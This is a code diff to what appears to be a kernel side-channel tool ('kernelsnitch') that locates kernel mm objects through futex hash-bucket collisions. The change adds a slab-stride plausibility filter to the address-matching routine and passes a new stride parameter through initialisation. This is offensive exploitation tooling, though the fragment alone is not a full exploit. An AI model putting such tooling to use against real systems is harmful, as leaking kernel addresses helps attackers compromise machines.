@@ -5,6 +5,7 @@
 #include "futex_hash.h"
 #include "scan_bounds.h"
 #include "scan_grid.h"
+#include "slab_order.h"
 #include "kernel/constants.hpp"
 #include "kernel/target.h"
 
@@ -87,6 +88,8 @@ namespace ghostlock::kernelsnitch {
         volatile size_t verbose;
 
         size_t collisions;
+        /* mm object stride (profile); 0 disables the geometry filter. */
+        size_t object_stride;
         size_t thread_cnt;
         size_t cpu_cnt;
         size_t futex_hash_table_size;
@@ -232,6 +235,15 @@ namespace ghostlock::kernelsnitch {
     };
 
     static int32_t __mm_candidate_matches(struct kernelsnitch_shared_state *ks, size_t candidate) {
+        /* Only an address that can be an mm object (stride-aligned inside a
+         * supported slab order) may match: a false hash hit at a structurally
+         * impossible address must not stop the sweep. A wrong profile stride
+         * turns this into a not-found refusal, never a wrong target. */
+        if (ks->object_stride != 0 &&
+            !ghostlock::kernelsnitch::slab_candidate_plausible(
+                candidate, static_cast<std::uint32_t>(ks->object_stride))) {
+            return 0;
+        }
         for (size_t i = 1; i < ks->collisions; ++i) {
             if (futex_hash_context_bucket(&ks->futex_hash, ks->futex_addrs[0], candidate) !=
                 futex_hash_context_bucket(&ks->futex_hash, ks->futex_addrs[i], candidate))
@@ -399,6 +411,7 @@ namespace ghostlock::kernelsnitch {
                                       size_t scan_outer_order,
                                       size_t __thread_cnt,
                                       size_t __collision_cnt,
+                                      size_t __object_stride,
                                       size_t __verbose,
                                       size_t __pin_cpu) {
         auto *ks = static_cast<KernelSnitchContext *>(SYSCHK(mmap(
@@ -416,6 +429,7 @@ namespace ghostlock::kernelsnitch {
         ks->cpu_cnt = online_cpu_cnt * 2;
         ks->thread_cnt = __thread_cnt;
         ks->collisions = __collision_cnt;
+        ks->object_stride = __object_stride;
         ks->verbose = __verbose;
 
         // unfortunately I have to use a the kernelsnitch_shared_state and mmap(shared) as find collisions and bruteforce might be in different processes!!!
@@ -828,11 +842,12 @@ namespace ghostlock::kernelsnitch {
                                                       size_t scan_outer_order,
                                                       size_t thread_cnt,
                                                       size_t collision_cnt,
+                                                      size_t object_stride,
                                                       size_t verbose,
                                                       size_t pin_cpu) noexcept {
             return KernelSnitchOwner(kernelsnitch::context_init(
-                scan_inner, scan_outer_order, thread_cnt, collision_cnt, verbose,
-                pin_cpu));
+                scan_inner, scan_outer_order, thread_cnt, collision_cnt,
+                object_stride, verbose, pin_cpu));
         }
 
         [[nodiscard]] KernelSnitchContext *get() const noexcept { return context_; }
